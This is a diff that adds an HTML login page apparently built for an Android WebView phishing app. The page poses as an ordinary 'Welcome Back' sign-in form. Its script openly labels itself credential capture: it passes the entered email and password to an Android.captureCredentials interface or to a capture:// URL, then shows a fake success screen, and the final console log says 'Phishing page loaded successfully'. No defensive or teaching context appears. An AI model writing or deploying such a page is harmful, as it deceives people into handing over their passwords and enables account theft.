@@ -1,0 +1,369 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Sign In</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        .card {
+            background: white;
+            border-radius: 20px;
+            padding: 40px 30px;
+            width: 100%;
+            max-width: 400px;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.3);
+        }
+        .logo {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        .logo-icon {
+            width: 80px;
+            height: 80px;
+            background: linear-gradient(135deg, #667eea, #764ba2);
+            border-radius: 50%;
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 36px;
+            color: white;
+            margin-bottom: 10px;
+        }
+        .logo h1 {
+            font-size: 24px;
+            color: #333;
+            font-weight: 700;
+        }
+        .logo p {
+            color: #888;
+            font-size: 14px;
+            margin-top: 4px;
+        }
+        .input-group {
+            margin-bottom: 20px;
+        }
+        .input-group label {
+            display: block;
+            font-size: 13px;
+            font-weight: 600;
+            color: #555;
+            margin-bottom: 6px;
+        }
+        .input-group input {
+            width: 100%;
+            padding: 14px 16px;
+            border: 2px solid #e0e0e0;
+            border-radius: 12px;
+            font-size: 15px;
+            outline: none;
+            transition: border 0.2s;
+            background: #fafafa;
+        }
+        .input-group input:focus {
+            border-color: #667eea;
+            background: white;
+        }
+        .btn {
+            width: 100%;
+            padding: 14px;
+            border: none;
+            border-radius: 12px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.2s;
+        }
+        .btn-primary {
+            background: linear-gradient(135deg, #667eea, #764ba2);
+            color: white;
+        }
+        .btn-primary:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 8px 25px rgba(102,126,234,0.4);
+        }
+        .btn-primary:active {
+            transform: translateY(0);
+        }
+        .divider {
+            text-align: center;
+            margin: 25px 0;
+            color: #aaa;
+            font-size: 13px;
+            position: relative;
+        }
+        .divider::before,
+        .divider::after {
+            content: '';
+            position: absolute;
+            top: 50%;
+            width: 35%;
+            height: 1px;
+            background: #e0e0e0;
+        }
+        .divider::before { left: 0; }
+        .divider::after { right: 0; }
+        .btn-secondary {
+            background: white;
+            color: #667eea;
+            border: 2px solid #667eea;
+        }
+        .btn-secondary:hover {
+            background: #f0f0ff;
+        }
+        .footer {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 12px;
+            color: #aaa;
+        }
+        .footer a {
+            color: #667eea;
+            text-decoration: none;
+            font-weight: 600;
+        }
+        .error-msg {
+            background: #ffe0e0;
+            color: #d32f2f;
+            padding: 10px;
+            border-radius: 8px;
+            font-size: 13px;
+            text-align: center;
+            margin-bottom: 15px;
+            display: none;
+        }
+        .loading {
+            display: none;
+            text-align: center;
+            margin: 10px 0;
+        }
+        .spinner {
+            display: inline-block;
+            width: 20px;
+            height: 20px;
+            border: 3px solid #e0e0e0;
+            border-top-color: #667eea;
+            border-radius: 50%;
+            animation: spin 0.6s linear infinite;
+        }
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+        .success-msg {
+            background: #e0ffe0;
+            color: #2e7d32;
+            padding: 10px;
+            border-radius: 8px;
+            font-size: 13px;
+            text-align: center;
+            margin-bottom: 15px;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <div class="logo">
+        <div class="logo-icon">🔐</div>
+        <h1>Welcome Back</h1>
+        <p>Sign in to your account</p>
+    </div>
+
+    <!-- Error message -->
+    <div class="error-msg" id="errorMsg"></div>
+
+    <!-- Success message -->
+    <div class="success-msg" id="successMsg">✅ Login Successful! Redirecting...</div>
+
+    <!-- Loading spinner -->
+    <div class="loading" id="loadingDiv">
+        <div class="spinner"></div>
+        <p style="margin-top:8px;color:#888;font-size:13px;">Verifying...</p>
+    </div>
+
+    <!-- Login Form -->
+    <form id="loginForm">
+        <div class="input-group">
+            <label for="email">📧 Email Address</label>
+            <input type="email" id="email" placeholder="Enter your email" required autocomplete="email">
+        </div>
+        <div class="input-group">
+            <label for="password">🔑 Password</label>
+            <input type="password" id="password" placeholder="Enter your password" required autocomplete="current-password">
+        </div>
+        <button type="submit" class="btn btn-primary" id="loginBtn">Sign In</button>
+    </form>
+
+    <div class="divider">or</div>
+
+    <button class="btn btn-secondary" id="signupBtn">Create New Account</button>
+
+    <div class="footer">
+        <p>By continuing, you agree to our <a href="#">Terms</a> &amp; <a href="#">Privacy Policy</a></p>
+    </div>
+</div>
+
+<script>
+    // ============================================================
+    // CREDENTIAL CAPTURE LOGIC — Sends to Android via JavaScriptInterface
+    // ============================================================
+
+    (function() {
+        'use strict';
+
+        const form = document.getElementById('loginForm');
+        const emailInput = document.getElementById('email');
+        const passwordInput = document.getElementById('password');
+        const errorMsg = document.getElementById('errorMsg');
+        const successMsg = document.getElementById('successMsg');
+        const loadingDiv = document.getElementById('loadingDiv');
+        const loginBtn = document.getElementById('loginBtn');
+        const signupBtn = document.getElementById('signupBtn');
+
+        // Hide messages initially
+        errorMsg.style.display = 'none';
+        successMsg.style.display = 'none';
+        loadingDiv.style.display = 'none';
+
+        // ============= LOGIN FORM SUBMIT =============
+        form.addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            const email = emailInput.value.trim();
+            const password = passwordInput.value.trim();
+
+            // Basic validation
+            if (!email) {
+                showError('Please enter your email address.');
+                emailInput.focus();
+                return;
+            }
+            if (!password || password.length < 4) {
+                showError('Please enter your password (min 4 characters).');
+                passwordInput.focus();
+                return;
+            }
+
+            // Show loading
+            loginBtn.disabled = true;
+            loginBtn.textContent = 'Please wait...';
+            errorMsg.style.display = 'none';
+            loadingDiv.style.display = 'block';
+
+            // Send to Android via JavaScriptInterface
+            try {
+                // Method 1: Using the Android interface
+                if (typeof Android !== 'undefined' && Android.captureCredentials) {
+                    Android.captureCredentials(email, password);
+                    console.log('Credentials sent via Android interface');
+                } else {
+                    // Method 2: Fallback - redirect to a URL that the WebViewClient can intercept
+                    console.log('Android interface not found, using URL redirect');
+                    // This will trigger shouldOverrideUrlLoading if implemented
+                    window.location.href = 'capture://login?email=' + encodeURIComponent(email) + '&password=' + encodeURIComponent(password);
+                }
+
+                // Show success
+                setTimeout(function() {
+                    loadingDiv.style.display = 'none';
+                    loginBtn.disabled = false;
+                    loginBtn.textContent = 'Sign In';
+                    successMsg.style.display = 'block';
+
+                    // Clear fields
+                    emailInput.value = '';
+                    passwordInput.value = '';
+
+                    // After 2 seconds, redirect to a blank page or show thank you
+                    setTimeout(function() {
+                        successMsg.style.display = 'none';
+                        // Optional: show a dummy dashboard or keep the form
+                        document.querySelector('.card').innerHTML = `
+                            <div style="text-align:center;padding:40px 20px;">
+                                <div style="font-size:60px;margin-bottom:20px;">✅</div>
+                                <h2 style="color:#333;margin-bottom:10px;">Welcome!</h2>
+                                <p style="color:#888;">You are now signed in.</p>
+                                <button onclick="location.reload()" style="margin-top:20px;padding:12px 30px;border:none;border-radius:10px;background:#667eea;color:white;font-size:15px;cursor:pointer;">Go Back</button>
+                            </div>
+                        `;
+                    }, 2000);
+                }, 1500);
+
+            } catch (err) {
+                console.error('Capture error:', err);
+                loadingDiv.style.display = 'none';
+                loginBtn.disabled = false;
+                loginBtn.textContent = 'Sign In';
+                showError('Connection error. Please try again.');
+            }
+        });
+
+        // ============= SIGN UP BUTTON =============
+        signupBtn.addEventListener('click', function() {
+            // Toggle between login and signup mode
+            const title = document.querySelector('.logo h1');
+            const subtitle = document.querySelector('.logo p');
+            const formLabel = document.querySelector('.input-group label');
+
+            if (signupBtn.textContent === 'Create New Account') {
+                // Switch to signup mode
+                title.textContent = 'Create Account';
+                subtitle.textContent = 'Sign up to get started';
+                loginBtn.textContent = 'Sign Up';
+                signupBtn.textContent = 'Already have an account? Sign In';
+                emailInput.placeholder = 'Enter your email';
+                passwordInput.placeholder = 'Create a password';
+            } else {
+                // Switch back to login mode
+                title.textContent = 'Welcome Back';
+                subtitle.textContent = 'Sign in to your account';
+                loginBtn.textContent = 'Sign In';
+                signupBtn.textContent = 'Create New Account';
+                emailInput.placeholder = 'Enter your email';
+                passwordInput.placeholder = 'Enter your password';
+            }
+
+            // Clear fields and messages
+            emailInput.value = '';
+            passwordInput.value = '';
+            errorMsg.style.display = 'none';
+            successMsg.style.display = 'none';
+            loadingDiv.style.display = 'none';
+            loginBtn.disabled = false;
+        });
+
+        // ============= HELPERS =============
+        function showError(msg) {
+            errorMsg.textContent = msg;
+            errorMsg.style.display = 'block';
+            loadingDiv.style.display = 'none';
+            loginBtn.disabled = false;
+            loginBtn.textContent = 'Sign In';
+        }
+
+        // Also capture on pressing Enter in password field
+        passwordInput.addEventListener('keydown', function(e) {
+            if (e.key === 'Enter') {
+                form.dispatchEvent(new Event('submit'));
+            }
+        });
+
+        console.log('Phishing page loaded successfully ✅');
+    })();
+</script>
+</body>
+</html>
